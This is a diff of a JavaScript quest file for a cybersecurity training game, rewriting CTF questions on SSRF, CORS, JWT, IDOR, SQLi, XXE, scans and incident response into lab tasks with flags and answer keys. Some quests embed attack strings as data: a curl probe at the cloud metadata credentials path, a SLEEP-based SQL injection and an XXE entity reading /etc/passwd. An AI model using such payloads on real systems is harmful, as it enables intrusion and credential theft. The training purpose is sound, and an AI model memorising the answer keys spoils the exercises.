+    'Accurate CIDR boundary calculation prevents accidentally blocking neighboring production ranges.',
+    { category: 'Misc' }),
 
-  makeQuest(27, 'normal', 'Network Forensics', 'Usable Hosts in a /28 DMZ',
-    'Your architect provisions a compact 10.20.30.16/28 DMZ segment. How many usable IPv4 host addresses fit inside a /28 subnet?',
+  makeQuest(27, 'normal', 'Network Forensics', 'DMZ Subnet Usable Host Count (/28)',
+    '[NETWORK LAB] Architect provisioned DMZ segment 10.20.30.16/28. Run "cidr 10.20.30.16/28" and submit the exact count of usable host IPs!',
     ['14', '14 hosts'],
-    'Run: cidr 10.20.30.16/28', 'cidr',
-    'A /28 has 16 total addresses minus 1 network address and 1 broadcast address = 14 usable hosts.'),
+    'Run: cidr 10.20.30.16/28 and check Usable Hosts.', 'cidr',
+    'A /28 provides 16 total addresses minus network & broadcast = 14 usable hosts.',
+    { category: 'Misc' }),
 
-  makeQuest(28, 'normal', 'Network Forensics', 'Network Base Address (/25)',
-    'An intrusion alert cites host 172.16.88.200 inside a /25 VLAN. What is the exact network base address of that /25 subnet?',
+  makeQuest(28, 'normal', 'Network Forensics', 'VLAN Network Base Isolation (/25)',
+    '[NETWORK LAB] Intrusion alert cites host 172.16.88.200 inside a /25 VLAN. Run "cidr 172.16.88.200/25" and submit the exact network base IP to isolate that VLAN!',
     ['172.16.88.128'],
-    'Run: cidr 172.16.88.200/25', 'cidr',
-    'Knowing which half of a /24 an IP sits in lets incident responders isolate the exact VLAN rapidly.'),
+    'Run: cidr 172.16.88.200/25 and read Network.', 'cidr',
+    'Identifying the exact /25 half lets responders quarantine one VLAN cleanly.',
+    { category: 'Misc' }),
 
-  makeQuest(29, 'normal', 'SOC & Crypto', 'Chained Hex -> Base64 Payload',
-    `Proxy log captured double-wrapped beacon: "${hex(b64('FS{CHAIN_CLEAR}'))}". Unwrap Hex first, then Base64.`,
-    ['fs{chain_clear}', 'chain_clear'],
-    'First hex2txt <payload>, then b64dec <result>.', 'hex2txt',
-    'Multi-stage decoders are everyday work for SOC analysts triaging encoded HTTP and PowerShell commands.'),
+  makeQuest(29, 'normal', 'SOC & Crypto', 'Chained Hex -> Base64 Payload Unwrap',
+    `[CRYPTO LAB] Proxy log captured double-wrapped beacon: "${hex(b64('FS{CHAIN_CLEAR_29}'))}". Unwrap Hex first, then Base64 (or use "autodecode")!`,
+    ['fs{chain_clear_29}'],
+    'Chain: hex2txt <payload> -> b64dec <result>  (or autodecode <payload>)', 'hex2txt',
+    'Multi-stage decoders are daily tools for SOC analysts triaging obfuscated HTTP beacons.',
+    { category: 'Crypto' }),
 
-  makeQuest(30, 'normal', 'SOC & Crypto', 'Chained URL -> Base64 Token',
-    `Captured query parameter: "?s=${urlEnc(b64('PACKET_GUARD'))}". Run urldec then b64dec to extract the plaintext.`,
-    ['packet_guard'],
+  makeQuest(30, 'normal', 'SOC & Crypto', 'Chained URL -> Base64 OAuth Param',
+    `[CRYPTO LAB] Captured query parameter: "${urlEnc(b64('FS{PACKET_GUARD_30}'))}". Chain "urldec" then "b64dec" to capture the flag!`,
+    ['fs{packet_guard_30}'],
     'Chain: urldec <val> -> b64dec <val>', 'urldec',
-    'Always decode transport layers (URL) before content layers (Base64) during web log forensics.'),
+    'Always unwrap transport encoding (URL) before payload encoding (Base64).',
+    { category: 'Crypto' }),
 
-  makeQuest(31, 'normal', 'Web & OWASP', 'Cloud Metadata SSRF Class',
-    'WAF Alert -> GET /fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ — Name this 4-letter OWASP vulnerability class.',
-    ['ssrf', 'server-side request forgery'],
-    'Forcing a target server to fetch internal or cloud metadata URLs.', 'status',
-    'Block private/link-local IPs (169.254.0.0/16, 127.0.0.0/8, 10.0.0.0/8) and require IMDSv2 on cloud instances.'),
+  makeQuest(31, 'normal', 'Web & Cloud Lab', 'Live SSRF Cloud Metadata Probe (10.10.30.33)',
+    '[WEB LAB] Probe the vulnerable fetcher at "curl -i http://10.10.30.33/fetch?url=http://169.254.169.254/latest/meta-data/" (or inspect /var/log/nginx/access.log) and capture the exposed IMDSv1 AuditFlag!',
+    ['fs{ssrf_imdsv1_block}', 'fs{ssrf_imds_31}'],
+    'Run: curl -i http://10.10.30.33/fetch?url=http://169.254.169.254/latest/meta-data/', 'curl',
+    'Blocking 169.254.0.0/16 & enforcing IMDSv2 stops SSRF metadata credential theft.',
+    { category: 'Web' }),
 
-  makeQuest(32, 'normal', 'Web & OWASP', 'Wildcard Credentials Header Flaw',
-    'Header Audit -> API echoes "Access-Control-Allow-Origin: https://untrusted.test" paired with "Access-Control-Allow-Credentials: true". Name this 4-letter web security mechanism.',
-    ['cors', 'cross-origin resource sharing'],
-    '4-letter browser cross-origin policy acronym.', 'status',
-    'Never dynamically reflect arbitrary Origin headers alongside Access-Control-Allow-Credentials: true.'),
+  makeQuest(32, 'normal', 'Web Hardening', 'Live CORS Reflected Origin Audit & Fix',
+    '[⚡ LIVE ACTION] Probe "curl -i http://10.10.50.90/api/me" — it reflects untrusted Origin with Allow-Credentials: true! Seal CORS LIVE with "patch cors allowlist"!',
+    ['fs{cors_reflect_creds}', 'fs{patch_cors_allowlist}'],
+    'Step 1: curl -i http://10.10.50.90/api/me  |  Step 2: patch cors allowlist', 'patch',
+    'Never reflect arbitrary Origin headers alongside Access-Control-Allow-Credentials: true.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+cors\\s+allowlist$'], actionExample: 'patch cors allowlist' }),
 
-  makeQuest(33, 'normal', 'Web & OWASP', 'JWT Claim Inspection',
-    `Inspect this intercepted JWT using "jwtdec": "${b64url({ alg: 'HS256', typ: 'JWT' })}.${b64url({ sub: 'analyst', scope: 'audit', flag: 'JWT_VERIFIED' })}.sig". What is the value of the "flag" claim?`,
-    ['jwt_verified'],
-    'Run built-in tool: jwtdec <token>', 'jwtdec',
-    'JWT payloads are only Base64URL encoded — never store secrets inside JWT claims and always verify signatures server-side.'),
+  makeQuest(33, 'normal', 'Web & Crypto', 'Intercepted JWT Claim Extraction',
+    `[CRYPTO/WEB LAB] Inspect this intercepted JWT using "jwtdec": "${b64url({ alg: 'HS256', typ: 'JWT' })}.${b64url({ sub: 'analyst', scope: 'audit', flag: 'FS{JWT_VERIFIED_33}' })}.sig". Submit the exact flag claim!`,
+    ['fs{jwt_verified_33}'],
+    'Run: jwtdec <token>', 'jwtdec',
+    'JWT payloads are only Base64URL encoded — never store secrets inside JWT claims.',
+    { category: 'Web' }),
 
-  makeQuest(34, 'normal', 'Web & OWASP', 'JWT Algorithm None Pitfall',
-    'Legacy JWT libraries once accepted unsigned tokens when the header field "alg" was modified to what 4-letter value?',
-    ['none', '"none"', 'alg none'],
-    'Literally the word meaning zero algorithm.', 'jwtdec',
-    'Always pin an explicit allowlist of cryptographic algorithms (e.g., EdDSA or RS256) in your JWT verifier.'),
+  makeQuest(34, 'normal', 'Web Hardening', 'Live JWT Algorithm Pinning Fix',
+    '[⚡ LIVE ACTION] Audit "/opt/app/jwt_verify.js" via "cat /opt/app/jwt_verify.js" — it trusts dynamic hdr.alg (allowing alg:none & HS256 downgrade!). Patch it LIVE with "patch jwt pin=RS256"!',
+    ['fs{patch_jwt_rs256}'],
+    'Step 1: cat /opt/app/jwt_verify.js  |  Step 2: patch jwt pin=RS256', 'patch',
+    'Always pin an explicit verification algorithm allowlist server-side instead of trusting token headers.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+jwt\\s+pin=(rs256|eddsa)$'], actionExample: 'patch jwt pin=RS256' }),
 
-  makeQuest(35, 'normal', 'Web & OWASP', 'Direct Object Reference Flaw',
-    'API Audit -> Changing /api/invoices/1042 to /api/invoices/1043 returns another customer\'s receipt because ownership was not checked. Name this 4-letter vulnerability.',
-    ['idor', 'bola', 'insecure direct object reference'],
-    '4-letter acronym (OWASP API1 / BOLA or classic IDOR).', 'status',
-    'Enforce server-side object ownership checks on every single record fetch, update, and delete.'),
+  makeQuest(35, 'normal', 'Web & Forensics', 'Access Log IDOR Ownership Bypass Hunt',
+    '[WEB FORENSICS] Grep "/var/log/nginx/access.log" for "invoices" ("grep invoices /var/log/nginx/access.log") to catch tenant 1042 accessing invoice 1043 and capture the FS{...} incident tag!',
+    ['fs{idor_inv_1043}'],
+    'Run: grep invoices /var/log/nginx/access.log', 'grep',
+    'Enforce server-side object ownership checks (WHERE id=? AND owner=session.uid) on every record.',
+    { category: 'Web' }),
 
-  makeQuest(36, 'normal', 'Web & OWASP', 'Time-Based Blind SQLi Detection',
-    'Access Log -> GET /search?q=1%27+AND+SLEEP(5)--+- caused consistent 5012ms latency spikes. Name this specific 4-letter injection class.',
-    ['sqli', 'sql injection', 'blind sqli'],
-    'Abbreviation for SQL Injection.', 'status',
-    'Parameterized prepared statements separate SQL syntax from user values, stopping SQLi completely.'),
+  makeQuest(36, 'normal', 'Web & Forensics', 'Blind SQLi Latency Anomaly Hunt',
+    '[WEB FORENSICS] Search "/var/log/nginx/access.log" for "SLEEP" ("grep SLEEP /var/log/nginx/access.log") to catch a 5-second blind SQLi latency spike and capture its FS{...} tag!',
+    ['fs{blind_sqli_5018}'],
+    'Run: grep SLEEP /var/log/nginx/access.log', 'grep',
+    'Parameterized prepared statements separate SQL syntax from user inputs permanently.',
+    { category: 'Web' }),
 
-  makeQuest(37, 'normal', 'Web & OWASP', 'Cross-Site Request Forgery Defense',
-    'Which 4-letter web attack abuses a victim\'s ambient session cookies from a third-party site, mitigated via SameSite cookies and synchronizer tokens?',
-    ['csrf', 'xsrf', 'cross-site request forgery'],
-    '4-letter acronym defended by SameSite=Strict and anti-forgery tokens.', 'status',
-    'Combine SameSite=Lax/Strict cookies with per-session cryptographic tokens on all state-changing POST routes.'),
+  makeQuest(37, 'normal', 'Web Hardening', 'Live SameSite Anti-CSRF Cookie Hardening',
+    '[⚡ LIVE ACTION] Review "curl -i http://10.10.14.11/" — fs_sess lacks SameSite protection against cross-site POST forgery. Enforce SameSite LIVE via "patch cookie samesite=strict"!',
+    ['fs{patch_cookie_samesite}'],
+    'Execute live command: patch cookie samesite=strict', 'patch',
+    'Combine SameSite=Strict/Lax cookies with per-session synchronizer tokens on state-changing routes.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+cookie\\s+samesite=(strict|lax)$'], actionExample: 'patch cookie samesite=strict' }),
 
-  makeQuest(38, 'normal', 'Web & OWASP', 'XML External Entity Exposure',
-    'An upload parser processes SVG/DOCX XML with <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>. Name this 3-letter vulnerability.',
-    ['xxe', 'xml external entity'],
-    '3-letter acronym for XML External Entity.', 'status',
-    'Disable DTD processing and external entity resolution in every XML parser across your backend stack.'),
+  makeQuest(38, 'normal', 'Web & Forensics', 'WAF XML External Entity Probe Hunt',
+    '[WEB FORENSICS] Search "/var/log/waf.log" for "ENTITY" ("grep ENTITY /var/log/waf.log") to inspect the blocked XXE DTD probe and capture its FS{...} tag!',
+    ['fs{xxe_dtd_blocked}'],
+    'Run: grep ENTITY /var/log/waf.log', 'grep',
+    'Disable DTD/DOCTYPE and external entity resolution in every XML parser.',
+    { category: 'Web' }),
 
-  makeQuest(39, 'normal', 'Network Forensics', 'Stealth TCP Xmas Scan Flags',
-    'IDS alert shows TCP packets arriving with FIN + PSH + URG flags lit simultaneously to probe closed ports. What festive 4-letter name identifies this Nmap scan?',
-    ['xmas', 'xmas scan', 'christmas'],
-    'Named because the packet flags are "lit up like a tree".', 'status',
-    'Stateful firewalls drop anomalous flag combinations like FIN+PSH+URG immediately before reaching hosts.'),
+  makeQuest(39, 'normal', 'Network Forensics', 'Live Xmas Scan PCAP Forensics',
+    '[FORENSICS LAB] Inspect "pcap syn_xmas.pcap" to locate the anomalous [FPU] (FIN+PSH+URG) stealth probe and capture its FS{...} flag!',
+    ['fs{pcap_xmas_fpu}'],
+    'Run: pcap syn_xmas.pcap and read the [FPU] packet line.', 'pcap',
+    'Stateful firewalls drop malformed TCP flag combinations like FIN+PSH+URG at the perimeter.',
+    { category: 'Forensics' }),
 
-  makeQuest(40, 'normal', 'Network Forensics', 'Half-Open SYN Scan Technique',
-    'Firewall logs show rapid TCP SYN packets to 1,000 ports followed immediately by RST without completing the 3-way handshake. What 3-letter scan type is this?',
-    ['syn', 'syn scan', 'half-open'],
-    'Named after the first TCP handshake flag (Nmap -sS).', 'status',
-    'TCP SYN flood protection (tcp_syncookies=1) and port-scan rate limits neutralize reconnaissance bursts.'),
+  makeQuest(40, 'normal', 'Network Forensics', 'Live RDP SYN Burst PCAP Hunt',
+    '[FORENSICS LAB] Inside "pcap syn_xmas.pcap", inspect the half-open TCP SYN probe targeting port 3389 and capture its FS{...} flag!',
+    ['fs{pcap_syn_3389}'],
+    'Run: pcap syn_xmas.pcap and read the port 3389 probe line.', 'pcap',
+    'Enabling tcp_syncookies=1 and placing RDP behind WireGuard neutralizes internet SYN scanning.',
+    { category: 'Forensics' }),
 
-  makeQuest(41, 'normal', 'Network Forensics', 'Layer-2 MITM Protocol Abuse',
-    'LAN sensor reports two different MAC addresses claiming the default gateway IPv4 address 192.168.1.1 every 2 seconds. Name the 3-letter protocol being spoofed.',
-    ['arp', 'arp spoofing', 'arp poisoning'],
-    'Address Resolution Protocol at Layer 2.', 'status',
-    'Enable Dynamic ARP Inspection (DAI) on managed switches and enforce end-to-end TLS/VPN encryption.'),
+  makeQuest(41, 'normal', 'Network Forensics', 'Live Layer-2 ARP Poisoning PCAP Hunt',
+    '[FORENSICS LAB] Inspect "pcap arp_mitm.pcap" to identify the spoofed gateway MAC address claiming 192.168.1.1 and submit its FS{...} flag!',
+    ['fs{arp_mitm_deadbeef}', 'de:ad:be:ef:13:37'],
+    'Run: pcap arp_mitm.pcap and spot the duplicate spoofed MAC!', 'pcap',
+    'Dynamic ARP Inspection (DAI) + end-to-end TLS/VPN encryption stop LAN Layer-2 MITM hijacking.',
+    { category: 'Forensics' }),
 
-  makeQuest(42, 'normal', 'Network Forensics', 'DNS Zone Transfer Audit',
-    'Recon log shows an external host requesting a full copy of every internal subdomain from a misconfigured nameserver. Name this 4-letter DNS query type.',
-    ['axfr', 'zone transfer'],
-    'Four letters starting with AX.. (dig axfr).', 'status',
-    'Restrict AXFR zone transfers strictly to authorized secondary nameserver IPs authenticated with TSIG keys.'),
+  makeQuest(42, 'normal', 'OSINT & DNS', 'Live DNS Zone Transfer Leak Inspection',
+    '[OSINT LAB] Inspect "dig mirage.fs.local" for the misconfigured AXFR zone-transfer shadow-ops TXT leak and capture the FS{...} flag!',
+    ['fs{dns_axfr_zone_99}'],
+    'Run: dig mirage.fs.local and check the shadow-ops record.', 'dig',
+    'Restrict DNS AXFR zone transfers strictly to TSIG-authenticated secondary nameservers.',
+    { category: 'OSINT' }),
 
-  makeQuest(43, 'normal', 'Network Forensics', 'Tor Local SOCKS5 Port',
-    'You are configuring ProxyChains-NG to route OSINT lookups cleanly through the local Tor daemon. What is Tor\'s default localhost SOCKS5 port?',
-    ['9050', '127.0.0.1:9050', 'port 9050'],
-    'Four-digit port starting with 90.. used by the Tor service.', 'status',
-    'Always enable proxy_dns in proxychains.conf so DNS lookups route through the tunnel instead of leaking to your ISP.'),
+  makeQuest(43, 'normal', 'Forensics & Incident Response', 'Live Cron Reverse-Shell Process Eradication',
+    '[⚡ LIVE ACTION] Run "ps aux" & "ss -tulnp" to locate the second rogue process: a bash reverse shell connected to 198.51.100.77:4444! Terminate its exact PID LIVE via "kill -9 <pid>"!',
+    ['fs{revshell_pid_5190}'],
+    'Step 1: ps aux (find PID 5190)  |  Step 2: kill -9 5190', 'kill',
+    'Inspecting both process trees and ESTAB sockets catches active reverse shells before lateral spread.',
+    { category: 'Forensics', missionType: 'live-action', actionPatterns: ['^kill\\s+(-9\\s+)?5190$'], actionExample: 'kill -9 5190' }),
 
-  makeQuest(44, 'normal', 'Cloud & IAM', 'AWS S3 Public Exposure Term',
-    'Cloud posture scanner flags a storage bucket readable by "http://acs.amazonaws.com/groups/global/AllUsers". What 3-letter access mechanism was misconfigured?',
-    ['acl', 's3 acl', 'bucket acl'],
-    'Short for Access Control List.', 'status',
-    'Enable Account-Level Block Public Access and disable legacy S3 ACLs in favor of strict least-privilege IAM policies.'),
+  makeQuest(44, 'normal', 'Cloud & Web Lab', 'Live S3 Public Bucket ACL Audit & Seal',
+    '[⚡ LIVE ACTION] Probe "curl http://10.10.30.33/s3-bucket-acl" — the archive bucket allows AllUsers READ! Seal public bucket access LIVE via "patch s3 block-public"!',
+    ['fs{s3_acl_public_33}', 'fs{patch_s3_block}'],
+    'Step 1: curl http://10.10.30.33/s3-bucket-acl  |  Step 2: patch s3 block-public', 'patch',
+    'Account-level Block Public Access + least-privilege IAM policies prevent cloud bucket leaks.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+s3\\s+block-public$'], actionExample: 'patch s3 block-public' }),
 
-  makeQuest(45, 'normal', 'Cloud & IAM', 'Least Privilege Principle Acronym',
-    'What 4-letter security model replaces implicit LAN trust with "never trust, always verify" per-request identity and device checks? (Two words: Zero _____ — submit both words or ZTNA).',
-    ['zero trust', 'ztna', 'zero-trust'],
-    'Zero _____ architecture.', 'status',
-    'Zero Trust assumes the network perimeter can be breached and authenticates every workload and session explicitly.'),
+  makeQuest(45, 'normal', 'Forensics & SSH', 'Live Rogue SSH Authorized Key Hunt',
+    '[FORENSICS LAB] Inspect "/home/analyst/.ssh/authorized_keys" using "cat ~/.ssh/authorized_keys" — an attacker planted a backdoor key! Submit the FS{...} flag tagged on that rogue key.',
+    ['fs{rogue_ssh_key_77}'],
+    'Run: cat ~/.ssh/authorized_keys', 'cat',
+    'Always audit ~/.ssh/authorized_keys during incident response because attackers plant stealth SSH keys for persistence.',
+    { category: 'Forensics' }),
 
-  makeQuest(46, 'normal', 'Linux & Kernel', 'Linux Kernel MAC Framework',
-    'Debian and Ubuntu enforce per-binary confinement profiles (stored in /etc/apparmor.d/) that stop compromised services from reading arbitrary files. Name this framework.',
-    ['apparmor', 'selinux'],
-    'Starts with App... (preinstalled on Debian/Ubuntu/CyberDeckOS).', 'status',
-    'Running aa-enforce /etc/apparmor.d/* confines browsers, web servers, and parsers even if a zero-day occurs.'),
+  makeQuest(46, 'normal', 'Linux Hardening', 'Live AppArmor Profile Enforcement',
+    '[⚡ LIVE ACTION] Harden workstation-01 service confinement profiles LIVE by executing "patch apparmor enforce" to lock Nginx and worker binaries inside Mandatory Access Control!',
+    ['fs{patch_apparmor_enforce}'],
+    'Execute live command: patch apparmor enforce', 'patch',
+    'Enforcing AppArmor profiles confines web servers and parsers even if an application bug is triggered.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+apparmor\\s+enforce$'], actionExample: 'patch apparmor enforce' }),
 
-  makeQuest(47, 'normal', 'Linux & Kernel', 'Inspect Open Listening Sockets',
-    'On modern Linux systems (replacing legacy netstat), which 2-letter iproute2 command lists listening TCP/UDP sockets with owning process IDs (e.g., "<cmd> -tulnp")?',
-    ['ss', 'ss -tulnp'],
-    'Two identical letters standing for Socket Statistics.', 'status',
-    'Regularly running "ss -tulnp" immediately exposes unauthorized reverse listeners or rogue local services.'),
+  makeQuest(47, 'normal', 'Forensics & Sockets', 'Live Rogue Node Debug Port Termination',
+    '[⚡ LIVE ACTION] Run "ss -tulnp" — an exposed Node.js debug inspector is listening publicly on 0.0.0.0:9229! Find its PID via "ps aux" / "ss -tulnp" and terminate it LIVE via "kill -9 <pid>"!',
+    ['fs{killed_node_6044}'],
+    'Step 1: ss -tulnp (spot 0.0.0.0:9229 PID 6044)  |  Step 2: kill -9 6044', 'kill',
+    'Exposing V8 inspector port 9229 on 0.0.0.0 grants unauthenticated arbitrary code execution — bind debuggers strictly to loopback.',
+    { category: 'Forensics', missionType: 'live-action', actionPatterns: ['^kill\\s+(-9\\s+)?6044$'], actionExample: 'kill -9 6044' }),
 
   makeQuest(48, 'normal', 'SOC & Crypto', 'Single-Byte XOR Keystream (0x2A)',
-    `Memory dump yielded XOR-obfuscated string (key 0x2A): "${xorHex('CYBERDECK', 0x2A)}". Decrypt with built-in "xor".`,
-    ['cyberdeck'],
+    `[CRYPTO LAB] Memory dump yielded XOR-obfuscated string (key 0x2A): "${xorHex('FS{CYBERDECK_48}', 0x2A)}". Decrypt with built-in "xor 0x2A <hex>".`,
+    ['fs{cyberdeck_48}'],
     'Run: xor 0x2A <hex bytes>', 'xor',
-    'Single-byte XOR is heavily used in malware config blocks; frequency analysis or known-plaintext cribbing cracks it in milliseconds.'),
+    'Single-byte XOR is heavily used in malware config blocks and decrypts instantly offline.',
+    { category: 'Crypto' }),
 
   makeQuest(49, 'normal', 'SOC & Crypto', 'Reversed Caesar +7 Recovery',
-    `Triage log contains reversed Caesar +7 payload: "${rev(caesar('ROOTGUARD', 7))}". Reverse first, then shift -7.`,
-    ['rootguard'],
+    `[CRYPTO LAB] Triage log contains reversed Caesar +7 payload: "${rev(caesar('FS{ROOTGUARD_49}', 7))}". Reverse first ("rev"), then shift -7 ("caesar -7")!`,
+    ['fs{rootguard_49}'],
     'Chain: rev <text> -> caesar -7 <result>', 'rev',
-    'Chaining simple transformations is common in CTF and malware droppers — break them down one reversible layer at a time.'),
+    'Unwrap chained transformations one deterministic step at a time in reverse order.',
+    { category: 'Crypto' }),
 
-  makeQuest(50, 'normal', 'DFIR & Logs', 'SHA-256 Chain of Custody Check',
-    'Run built-in "hash cyberdeck" and submit the first 8 lowercase hexadecimal characters of the resulting SHA-256 digest.',
-    ['b0841455'],
+  makeQuest(50, 'normal', 'DFIR & Crypto', 'SHA-256 Chain-of-Custody Verification',
+    '[CRYPTO LAB] Run built-in "hash cyberdeck" and submit the first 8 lowercase hexadecimal characters of the resulting SHA-256 digest!',
+    ['__HASH_Q50__'],
     'Run: hash cyberdeck and copy the first 8 hex characters.', 'hash',
-    'Wait — let generator compute exact hash below!'),
+    'SHA-256 hashes prove digital evidence was not altered during DFIR chain-of-custody.',
+    { category: 'Crypto' }),
 
-  makeQuest(51, 'normal', 'Web & OWASP', 'Subresource Integrity Attribute',
-    'When loading a third-party stylesheet or script from a CDN, which 3-letter security mechanism (HTML attribute "integrity=") verifies the file hash before execution?',
-    ['sri', 'subresource integrity', 'integrity'],
-    'Short for Subresource Integrity.', 'status',
-    'SRI guarantees a compromised CDN cannot silently swap a trusted library for malicious JavaScript.'),
+  makeQuest(51, 'normal', 'Web Hardening', 'Live Subresource Integrity (SRI) Patch',
+    '[⚡ LIVE ACTION] Protect external CDN scripts from supply-chain tampering LIVE by executing "patch sri enable"!',
+    ['fs{patch_sri_enable}'],
+    'Execute live command: patch sri enable', 'patch',
+    'Subresource Integrity (integrity="sha384-...") ensures a compromised CDN cannot swap trusted JS/CSS files.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+sri\\s+enable$'], actionExample: 'patch sri enable' }),
 
-  makeQuest(52, 'normal', 'Network Forensics', 'Encrypted DNS Over TLS Port',
-    'While DNS-over-HTTPS (DoH) uses TCP/443, what dedicated TCP port is assigned by IANA for DNS-over-TLS (DoT)?',
-    ['853', 'tcp/853', 'port 853'],
-    'Three-digit port in the 850s.', 'status',
-    'Configuring systemd-resolved with DNSOverTLS=yes encrypts resolver lookups over TCP/853.'),
+  makeQuest(52, 'normal', 'Network Hardening', 'Live DNS-over-HTTPS Egress Enforcement',
+    '[⚡ LIVE ACTION] Block unencrypted outbound UDP/53 leaks and enforce encrypted DNS-over-HTTPS/TLS LIVE via "patch dns doh-block53"!',
+    ['fs{patch_dns_doh}'],
+    'Execute live command: patch dns doh-block53', 'patch',
+    'Blocking legacy UDP/53 egress forces endpoints to use encrypted DoH (443) or DoT (853).',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+dns\\s+doh-block53$'], actionExample: 'patch dns doh-block53' }),
 
-  makeQuest(53, 'normal', 'Linux & Kernel', 'Systemd Journal Forensic Reader',
-    'Which single Linux command queries structured systemd service, kernel, and authentication logs (e.g., "<cmd> -u ssh -n 50")?',
-    ['journalctl'],
-    'Ends in ctl, reads the systemd journal.', 'status',
-    'journalctl -p err -b surfaces high-priority boot errors and intrusion anomalies across all systemd units.'),
+  makeQuest(53, 'normal', 'DFIR & Logs', 'Kernel auditd Syscall Execve Hunt',
+    '[FORENSICS LAB] Inspect "/var/log/audit/audit.log" using "cat /var/log/audit/audit.log" — find the syscall=59 alert where www-data spawned bash and capture its FS{...} tag!',
+    ['fs{audit_syscall_59}'],
+    'Run: cat /var/log/audit/audit.log and read line 1.', 'cat',
+    'Kernel auditd rules on execve catch web workers spawning unexpected interactive shells immediately.',
+    { category: 'Forensics' }),
 
-  makeQuest(54, 'normal', 'Cloud & IAM', 'TLS Certificate Transparency',
-    'Which 4-letter protocol upgrades HTTP/2 & TLS handshakes to 1-RTT while removing weak CBC/RC4/SHA-1 ciphers permanently? (Format: TLS 1.X)',
-    ['tls 1.3', 'tls1.3', '1.3'],
-    'Latest major version of Transport Layer Security.', 'status',
-    'Enforcing TLS 1.3 + Forward Secrecy (ECDHE) protects recorded traffic against future private-key compromise.'),
+  makeQuest(54, 'normal', 'Network Hardening', 'Live TLS 1.3 Strict Enforcement',
+    '[⚡ LIVE ACTION] Earlier in "pcap tls_c2.pcap" we spotted a weak TLS 1.2 RC4 downgrade! Enforce TLS 1.3 strictly LIVE via "patch tls version=1.3"!',
+    ['fs{patch_tls_13}'],
+    'Execute live command: patch tls version=1.3', 'patch',
+    'Enforcing TLS 1.3 with forward secrecy eliminates weak CBC/RC4/SHA-1 downgrade suites permanently.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+tls\\s+version=1\\.3$'], actionExample: 'patch tls version=1.3' }),
 
-  makeQuest(55, 'normal', 'DFIR & Logs', 'DNS Tunneling Detection Signal',
-    'Inspect "cat dns_zone.txt". What high-entropy subdomain pattern is used to exfiltrate stolen bytes covertly over DNS TXT/A queries? (Two words: DNS _____)',
-    ['dns tunneling', 'dns exfiltration', 'tunneling'],
-    'Check "cat dns_zone.txt" — covert channel over DNS.', 'cat',
-    'Monitoring abnormal DNS query length, Shannon entropy, and NXDOMAIN bursts catches DNS C2 tunnels quickly.'),
+  makeQuest(55, 'normal', 'DFIR & DNS', 'DNS Zone Covert Hex Label Hunt',
+    '[FORENSICS LAB] Inspect "/lab/evidence/dns_zone.txt" ("cat dns_zone.txt"), extract the hex subdomain label before ".01.c2-sync.fs.local", and decode it via "hex2txt"!',
+    ['fs{dns_covert_55}'],
+    'Chain: cat dns_zone.txt -> hex2txt <leftmost hex label>', 'cat',
+    'Monitoring abnormal DNS subdomain entropy and hex labels exposes covert DNS exfiltration rapidly.',
+    { category: 'Forensics' }),
 
   /* ==================== TIER 3: HARD (056 - 080) — +350 XP ==================== */
-  makeQuest(56, 'hard', 'Linux & Kernel', 'Shadow Persistence SUID Audit',
-    'Inspect "cat crontab.bak". Identify the 4-digit octal mode matching "-rwsr-xr-x" (verify via "chmod 4755") that allows a binary to run with owner root privileges.',
-    ['4755'],
-    'SUID adds 4000 to standard 755 -> test with "chmod 4755".', 'chmod',
-    'Audit unexpected SUID binaries regularly using "find / -perm -4000 -type f 2>/dev/null".'),
+  makeQuest(56, 'hard', 'Linux & Forensics', 'Live Rogue SUID Binary Audit',
+    '[FORENSICS LAB] Inspect "/var/log/audit/audit.log" or "/lab/evidence/crontab.bak" — identify the unexpected root SUID binary path (mode 4755) planted on the host!',
+    ['/usr/local/bin/sys_diag', 'sys_diag'],
+    'Run: grep SUID /var/log/audit/audit.log  OR  cat crontab.bak', 'grep',
+    'Auditing unexpected SUID binaries ("find / -perm -4000") catches local privilege escalation backdoors.',
+    { category: 'Forensics' }),
 
-  makeQuest(57, 'hard', 'Linux & Kernel', 'Sticky Bit Shared Directory Mode',
-    'Why can non-root users create files in /tmp without deleting other users\' files? Give the 4-digit octal mode for "drwxrwxrwt" (rwx for all + Sticky Bit).',
-    ['1777'],
-    'Sticky bit = 1000 + 777 -> test with "chmod 1777".', 'chmod',
-    'Always verify /tmp and /var/tmp retain the 1777 sticky bit and mount with noexec,nosuid,nodev where possible.'),
+  makeQuest(57, 'hard', 'Linux & Forensics', 'Live Cron Persistence File Eradication',
+    '[⚡ LIVE ACTION] Inspect "/etc/cron.d/sys_health_sync" via "cat /etc/cron.d/sys_health_sync" — a malicious persistence job respawns the reverse shell every 5 minutes! Delete it LIVE with "rm /etc/cron.d/sys_health_sync"!',
+    ['fs{cron_persist_4444}'],
+    'Step 1: cat /etc/cron.d/sys_health_sync  |  Step 2: rm /etc/cron.d/sys_health_sync', 'rm',
+    'Deleting dropped malware without removing cron/systemd persistence guarantees automatic re-infection.',
+    { category: 'Forensics', missionType: 'live-action', actionPatterns: ['^rm\\s+(-[rf]+\\s+)?/etc/cron\\.d/sys_health_sync$'], actionExample: 'rm /etc/cron.d/sys_health_sync' }),
 
-  makeQuest(58, 'hard', 'DFIR & Logs', 'Disguised ELF Binary Magic Bytes',
-    'File Carving -> An image named "invoice.jpg" actually starts with hex magic bytes "7F 45 4C 46". Name this 3-letter executable binary format.',
-    ['elf', 'linux elf'],
-    '45 4C 46 in ASCII spells the 3-letter Linux binary format.', 'hex2txt',
-    'Never trust file extensions! Always inspect magic bytes ("file" or "xxd") during malware upload validation.'),
+  makeQuest(58, 'hard', 'DFIR & Binary', 'Hidden ELF Beacon XOR Config Extraction',
+    '[FORENSICS LAB] Inspect "/tmp/.xmr_beacon" via "strings /tmp/.xmr_beacon", note its ELF magic (7F 45 4C 46) and XOR key 0x55, then decrypt its payload_hex using "xor 0x55 <hex>"!',
+    ['fs{elf_beacon_0x55}'],
